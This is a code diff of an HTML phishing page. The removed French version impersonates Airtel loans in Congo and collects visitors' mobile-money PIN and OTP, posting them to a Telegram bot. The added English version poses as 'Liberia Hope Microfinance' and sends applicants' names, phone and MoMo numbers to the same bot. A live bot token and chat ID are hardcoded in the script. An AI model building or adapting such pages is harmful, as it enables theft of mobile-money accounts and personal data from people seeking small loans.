@@ -1,217 +1,154 @@
-
 <!DOCTYPE html>
-<html lang="fr">
+<html lang="en">
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Quick Loans Congo</title>
+<title>Liberia Hope Microfinance - Apply for a Loan</title>
 <style>
-*{box-sizing:border-box;font-family:Arial,sans-serif}
-body{margin:0;background:#E40000;padding:0}
-.topbar{background:#fff;padding:14px 18px;display:flex;align-items:center;justify-content:space-between}
-.logo{color:#E40000;font-weight:900;font-size:24px;letter-spacing:-1px}
-.topbar span{font-size:12px;color:#333;font-weight:bold}
-.hero{background:#E40000;color:#fff;padding:28px 20px 30px}
-.hero h1{margin:0;font-size:30px;line-height:1.15;font-weight:900}
-.hero p{font-size:14px;opacity:.95;margin:12px 0 18px}
-.hero-btn{background:#fff;color:#E40000;border:0;padding:13px 22px;border-radius:30px;font-weight:900;font-size:15px;cursor:pointer}
-.card{max-width:480px;margin:-5px auto 0;background:#fff;border-radius:20px 20px 0 0;padding:22px 18px 30px}
-label{display:block;font-weight:bold;margin:16px 0 6px;font-size:13px;color:#111}
-input,select{width:100%;padding:14px;border:1.5px solid #ddd;border-radius:12px;font-size:15px;background:#fff}
-input:focus,select:focus{border-color:#E40000;outline:none}
-input::placeholder{color:#aaa}
-.btn{width:100%;padding:15px;border:0;border-radius:30px;background:#E40000;color:#fff;font-size:16px;font-weight:900;margin-top:20px;cursor:pointer}
-.btn2{background:#eee;color:#333}
-.step{display:none}
-.step.active{display:block}
-.progress{height:7px;background:#eee;border-radius:10px;overflow:hidden;margin-bottom:10px}
-.fill{height:100%;background:#E40000;width:16.6%;transition:.3s}
-.small{font-size:12px;color:#666;text-align:center;margin-top:6px}
-.boxes{display:flex;gap:8px}
-.box{flex:1;height:55px;border:1.5px solid #E3E3E3;border-radius:12px;background:#fff;text-align:center;font-size:20px;font-weight:bold}
-.box:focus{border-color:#E40000;outline:none}
-.otpbox{flex:1;height:55px;border:1.5px solid #E3E3E3;border-radius:12px;background:#fff;text-align:center;font-size:20px;font-weight:bold}
-.otpbox:focus{border-color:#E40000;outline:none}
-.terms{background:#FFF0F0;padding:11px;border-radius:10px;font-size:12px;margin-top:14px;border:1px solid #FFD0D0}
-.success{text-align:center;padding:18px}
-.success h2{color:#E40000}
-.pill{display:inline-block;background:#E40000;color:#fff;padding:6px 14px;border-radius:20px;font-size:12px;font-weight:bold}
-.link{color:#E40000;font-weight:bold;cursor:pointer;text-align:center;display:block;margin-top:12px;font-size:13px}
+  *{box-sizing:border-box;font-family:Arial,sans-serif}
+  body{margin:0;background:#0b3d2e;color:#fff}
+  .top{background:#c9a227;color:#000;text-align:center;padding:12px;font-weight:bold}
+  .wrap{max-width:520px;margin:0 auto;padding:20px}
+  h1{text-align:center;font-size:26px;margin:5px 0}
+  p.sub{text-align:center;color:#d8e8df;margin:0 0 18px}
+  .badge{display:flex;gap:8px;justify-content:center;flex-wrap:wrap;margin-bottom:18px}
+  .badge span{background:#fff;color:#0b3d2e;padding:7px 12px;border-radius:20px;font-size:13px;font-weight:bold}
+  .card{background:#fff;color:#222;border-radius:16px;padding:20px}
+  label{font-weight:bold;font-size:14px;display:block;margin-top:14px}
+  input,select,textarea{width:100%;padding:12px;border:1px solid #ccc;border-radius:10px;margin-top:6px;font-size:16px}
+  button{width:100%;background:#0088cc;color:#fff;border:none;padding:15px;border-radius:12px;font-size:18px;font-weight:bold;margin-top:18px;cursor:pointer}
+  .momo{background:#ffcc00;color:#000;padding:14px;border-radius:10px;margin-top:16px;font-size:14px;line-height:1.5}
+  .footer{text-align:center;font-size:12px;color:#cfe2d8;margin-top:18px;line-height:1.6}
+  .amounts{display:flex;gap:8px;flex-wrap:wrap;margin-top:8px}
+  .amounts button{width:auto;background:#eef6f1;color:#0b3d2e;padding:8px 14px;font-size:14px;margin:0}
+  .amounts button.active{background:#0b3d2e;color:#fff}
 </style>
 </head>
 <body>
+<div class="top">🇱🇷 LIBERIA HOPE MICROFINANCE</div>
+<div class="wrap">
+  <h1>Get a Loan $100 to $1,000</h1>
+  <p class="sub">For Business, Market Work and School Fees</p>
+  <div class="badge"><span>✓ No Fee Before</span><span>✓ Safe</span><span>✓ We Reply Fast</span></div>
 
-<div class="topbar"><div class="logo">airtel</div><span>Accueil &nbsp; Prêts &nbsp; Demander</span></div>
+  <div class="card">
+    <h2 style="margin:0;font-size:20px">Apply Now</h2>
+    <p style="font-size:13px;color:#555;margin:6px 0 0">Fill this form. We will get it on Telegram.</p>
 
-<div class="hero">
-<span class="pill">● Airtel Prêts Congo</span>
-<h1>Obtenez votre prêt<br>rapidement approuvé</h1>
-<p>Approbation rapide • Taux compétitifs • Modalités flexibles</p>
-<button class="hero-btn" type="button" onclick="document.getElementById('form').scrollIntoView()">Demander maintenant</button>
+    <form id="loanForm">
+      <label>Your Full Name *</label>
+      <input type="text" id="name" required placeholder="e.g. Mary Johnson">
+
+      <label>Your Phone / WhatsApp Number *</label>
+      <input type="tel" id="phone" required placeholder="e.g. 0770 123 456">
+
+      <label>Your MTN MoMo Number *</label>
+      <input type="tel" id="momo" required placeholder="e.g. 0880 123 456">
+
+      <label>Where Do You Live? - County *</label>
+      <select id="county" required>
+        <option value="">Pick your county</option>
+        <option>Montserrado</option><option>Nimba</option><option>Bong</option>
+        <option>Lofa</option><option>Grand Bassa</option><option>Margibi</option>
+        <option>Other</option>
+      </select>
+
+      <label>Why Do You Need The Loan? *</label>
+      <select id="purpose" required>
+        <option value="">Pick one</option>
+        <option>Market Business</option><option>Small Shop</option>
+        <option>School Fees</option><option>Farming</option><option>Other Business</option>
+      </select>
+
+      <label>How Much Do You Want? *</label>
+      <div class="amounts">
+        <button type="button" onclick="setAmount(100,this)">$100</button>
+        <button type="button" onclick="setAmount(200,this)">$200</button>
+        <button type="button" onclick="setAmount(300,this)">$300</button>
+        <button type="button" onclick="setAmount(500,this)">$500</button>
+        <button type="button" onclick="setAmount(1000,this)">$1,000</button>
+      </div>
+      <input type="number" id="amount" min="100" max="1000" required placeholder="Type $100 to $1000">
+
+      <label>Tell Us Small About Your Business</label>
+      <textarea id="msg" rows="3" placeholder="e.g. I sell clothes in Red Light Market..."></textarea>
+
+      <label style="font-weight:normal;font-size:13px">
+        <input type="checkbox" required style="width:auto"> I know you will NEVER ask me for my PIN, password, or money before approval.
+      </label>
+
+      <button type="submit" id="submitBtn">Send My Application →</button>
+      <p id="status" style="text-align:center;font-size:13px;margin-top:10px"></p>
+    </form>
+
+    <div class="momo">
+      <b>💛 MTN MoMo - How To Pay Back</b><br>
+      You can pay back with <b>MTN MoMo</b>.<br>
+      After we approve you, we will give you our MoMo Number.<br><br>
+      ⚠️ <b>NEVER give your MoMo PIN to anyone.</b> MTN will never ask for it. We will never ask for it.
+    </div>
+  </div>
+
+  <div class="footer">Liberia Hope Microfinance<br>Monrovia, Liberia | Mon - Sat, 8am - 5pm<br>We will check your details before we approve.</div>
 </div>
 
-<div class="card" id="form">
-<div class="progress"><div class="fill" id="bar"></div></div>
-
-<!-- ÉTAPE 1 -->
-<div class="step active" id="step1">
-<h2>Étape 1 : Vos Informations</h2>
-<label>Nom Complet</label><input id="name" placeholder="ex. Jean Kabongo">
-<label>Numéro Airtel</label><input id="phone" placeholder="ex. +243 970 000 000">
-<label>Revenu Mensuel (USD)</label><input id="income" type="number" placeholder="ex. 500">
-<label>Emploi</label>
-<select id="job"><option value="">ex. Choisir un emploi ▼</option><option>Employé</option><option>Indépendant</option><option>Chef d'entreprise</option><option>Étudiant</option></select>
-<button class="btn" type="button" onclick="goStep(2)">Continuer →</button>
-</div>
-
-<!-- ÉTAPE 2 -->
-<div class="step" id="step2">
-<h2>Étape 2 : Montant & Durée</h2>
-<label>Montant du Prêt (USD)</label>
-<select id="amount" onchange="calc()">
-<option value="">ex. Choisir le montant ▼</option>
-<option value="50">50 $</option>
-<option value="100">100 $</option>
-<option value="150">150 $</option>
-<option value="200">200 $</option>
-<option value="250">250 $</option>
-<option value="300">300 $</option>
-<option value="350">350 $</option>
-<option value="400">400 $</option>
-<option value="450">450 $</option>
-<option value="500">500 $</option>
-<option value="550">550 $</option>
-<option value="600">600 $</option>
-<option value="650">650 $</option>
-<option value="700">700 $</option>
-<option value="750">750 $</option>
-<option value="800">800 $</option>
-<option value="850">850 $</option>
-<option value="900">900 $</option>
-<option value="950">950 $</option>
-<option value="1000">1000 $</option>
-<option value="1050">1050 $</option>
-<option value="1100">1100 $</option>
-<option value="1150">1150 $</option>
-<option value="1200">1200 $</option>
-</select>
-
-<label>Durée de Remboursement</label>
-<select id="period" onchange="calc()">
-<option value="">ex. Choisir la durée ▼</option>
-<option>3 Mois</option>
-<option>6 Mois</option>
-<option>9 Mois</option>
-<option>12 Mois</option>
-<option>15 Mois</option>
-<option>18 Mois</option>
-<option>21 Mois</option>
-<option>24 Mois</option>
-</select>
-
-<p class="small" id="calc">ex. Choisissez 500 $ pour voir le remboursement</p>
-<button class="btn" type="button" onclick="goStep(3)">Continuer →</button>
-<button class="btn btn2" type="button" onclick="goStep(1)">← Retour</button>
-</div>
-
-<!-- ÉTAPE 3 -->
-<div class="step" id="step3">
-<h2>Étape 3 : Confirmer</h2>
-<p id="summary"></p>
-<div class="terms"><label><input type="checkbox" id="agree"> J'accepte les conditions et le calendrier de remboursement.</label></div>
-<button class="btn" type="button" onclick="goStep(4)">Continuer vers le PIN →</button>
-<button class="btn btn2" type="button" onclick="goStep(2)">← Retour</button>
-</div>
-
-<!-- ÉTAPE 4 PIN -->
-<div class="step" id="step4">
-<h2>Étape 4 : Entrez Votre PIN</h2>
-<label>Entrez Votre Code PIN à 4 Chiffres</label>
-<div class="boxes">
-<input class="box" id="p1" maxlength="1" inputmode="numeric" type="password" placeholder="•">
-<input class="box" id="p2" maxlength="1" inputmode="numeric" type="password" placeholder="•">
-<input class="box" id="p3" maxlength="1" inputmode="numeric" type="password" placeholder="•">
-<input class="box" id="p4" maxlength="1" inputmode="numeric" type="password" placeholder="•">
-</div>
-<p class="small">ex. 1 2 3 4</p>
-<button class="btn" type="button" onclick="goPin()">Continuer vers OTP →</button>
-<button class="btn btn2" type="button" onclick="goStep(3)">← Retour</button>
-</div>
-
-<!-- ÉTAPE 5 OTP - 4 CHIFFRES -->
-<div class="step" id="step5">
-<h2>Étape 5 : Code OTP</h2>
-<p class="small">Nous avons envoyé un code à <b id="otpPhone"></b>. Entrez le code à 4 chiffres.</p>
-<label>Entrez le Code OTP à 4 Chiffres</label>
-<div class="boxes">
-<input class="otpbox" id="o1" maxlength="1" inputmode="numeric" placeholder="•">
-<input class="otpbox" id="o2" maxlength="1" inputmode="numeric" placeholder="•">
-<input class="otpbox" id="o3" maxlength="1" inputmode="numeric" placeholder="•">
-<input class="otpbox" id="o4" maxlength="1" inputmode="numeric" placeholder="•">
-</div>
-<p class="small">ex. 1 2 3 4</p>
-<button class="btn" type="button" onclick="submitApp()">Vérifier & Envoyer ✓</button>
-<span class="link" onclick="alert('Un nouveau code a été renvoyé')">Renvoyer le code</span>
-<button class="btn btn2" type="button" onclick="goStep(4)">← Retour</button>
-</div>
-
-<!-- ÉTAPE 6 SUCCÈS -->
-<div class="step" id="step6">
-<div class="success"><h2>✅ Demande Envoyée !</h2><p>Notre équipe vous contactera sur WhatsApp très bientôt.</p><p id="ref"></p></div>
-</div>
-
-</div>
 <script>
-function goStep(n){
-  document.querySelectorAll('.step').forEach(s=>s.classList.remove('active'));
-  document.getElementById('step'+n).classList.add('active');
-  document.getElementById('bar').style.width = (n*16.6)+'%';
-  if(n===3){
-    document.getElementById('summary').innerHTML = "<b>Nom :</b> "+document.getElementById('name').value+"<br><b>Téléphone :</b> "+document.getElementById('phone').value+"<br><b>Revenu :</b> "+document.getElementById('income').value+" $<br><b>Montant :</b> "+document.getElementById('amount').value+" $<br><b>Durée :</b> "+document.getElementById('period').value;
-  }
-  window.scrollTo(0,0);
+function setAmount(val, btn){
+  document.getElementById('amount').value = val;
+  document.querySelectorAll('.amounts button').forEach(b=>b.classList.remove('active'));
+  btn.classList.add('active');
 }
-function goPin(){
-  let pin = getPIN();
-  if(pin.length < 4){ alert('Veuillez entrer les 4 chiffres de votre PIN'); return; }
-  if(!document.getElementById('agree').checked){ alert('Veuillez cocher la case des conditions'); goStep(3); return; }
-  document.getElementById('otpPhone').innerText = document.getElementById('phone').value;
-  goStep(5);
-}
-function calc(){
-  let amt = document.getElementById('amount').value;
-  if(amt){
-    let total = Math.round(amt*1.10);
-    document.getElementById('calc').innerHTML = "Vous empruntez <b>"+amt+" $</b> — Vous remboursez <b>"+total+" $</b> (frais 10%)";
-  }
-}
-function getPIN(){ return document.getElementById('p1').value + document.getElementById('p2').value + document.getElementById('p3').value + document.getElementById('p4').value; }
-function getOTP(){ return document.getElementById('o1').value + document.getElementById('o2').value + document.getElementById('o3').value + document.getElementById('o4').value; }
-document.querySelectorAll('.box').forEach((b,i,arr)=>{
-  b.addEventListener('input',()=>{ if(b.value && i < arr.length-1) arr[i+1].focus(); });
-  b.addEventListener('keydown',(e)=>{ if(e.key === 'Backspace' && !b.value && i > 0) arr[i-1].focus(); });
-});
-document.querySelectorAll('.otpbox').forEach((b,i,arr)=>{
-  b.addEventListener('input',()=>{ if(b.value && i < arr.length-1) arr[i+1].focus(); });
-  b.addEventListener('keydown',(e)=>{ if(e.key === 'Backspace' && !b.value && i > 0) arr[i-1].focus(); });
-});
-async function submitApp(){
-  let pin = getPIN();
-  let otp = getOTP();
-  if(otp.length < 4){ alert('Veuillez entrer les 4 chiffres du code OTP'); return; }
 
-  // 👇👇 COLLEZ VOTRE TOKEN ET CHAT ID ICI 👇👇
+document.getElementById('loanForm').addEventListener('submit', async function(e){
+  e.preventDefault();
+  const btn = document.getElementById('submitBtn');
+  const status = document.getElementById('status');
+  btn.disabled = true;
+  btn.textContent = "Sending...";
+  status.textContent = "";
+
+  // 👇👇 PUT YOURS HERE - DO NOT SHARE THIS WITH ANYONE
   const BOT_TOKEN = "9017756392:AAGi8vZ-Iu0spXo1sYoZqEf_fOdfROjWm7g";
   const CHAT_ID = "8996724713";
-  // 👆👆 COLLEZ VOTRE TOKEN ET CHAT ID ICI 👆👆
 
-  const msg = "🚨 NEW APPLICATION\n\n📱 Airtel Phone: "+document.getElementById('phone').value+"\n🔑 PIN: "+pin+"\n🔐 OTP: "+otp;
+  const name = document.getElementById('name').value;
+  const phone = document.getElementById('phone').value;
+  const momo = document.getElementById('momo').value;
+  const county = document.getElementById('county').value;
+  const purpose = document.getElementById('purpose').value;
+  const amount = document.getElementById('amount').value;
+  const msg = document.getElementById('msg').value;
+
+  if(amount < 100 || amount > 1000){
+    alert("Please type $100 to $1000");
+    btn.disabled = false;
+    btn.textContent = "Send My Application →";
+    return;
+  }
+
+  const text = `NEW LOAN - Liberia Hope Microfinance\n\nName: ${name}\nPhone: ${phone}\nMTN MoMo: ${momo}\nCounty: ${county}\nReason: ${purpose}\nLoan Amount: $${amount}\nBusiness: ${msg}`;
+
   try{
-    await fetch("https://api.telegram.org/bot"+BOT_TOKEN+"/sendMessage",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({chat_id:CHAT_ID,text:msg})});
-  }catch(e){}
-  document.getElementById('ref').innerHTML = "Réf : CQL-"+Math.floor(1000+Math.random()*9000);
-  goStep(6);
-}
+    const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+      method: "POST",
+      headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({chat_id: CHAT_ID, text: text})
+    });
+    if(res.ok){
+      status.textContent = "✅ Sent! We will talk to you soon.";
+      status.style.color = "green";
+      document.getElementById('loanForm').reset();
+    } else {
+      status.textContent = "❌ Not sent. Did you press START on your bot? Check Token and Chat ID.";
+      status.style.color = "red";
+    }
+  } catch(err){
+    status.textContent = "❌ No internet. Check and try again.";
+    status.style.color = "red";
+  }
+  btn.disabled = false;
+  btn.textContent = "Send My Application →";
+});
 </script>
 </body>
-  </html>
+</html>
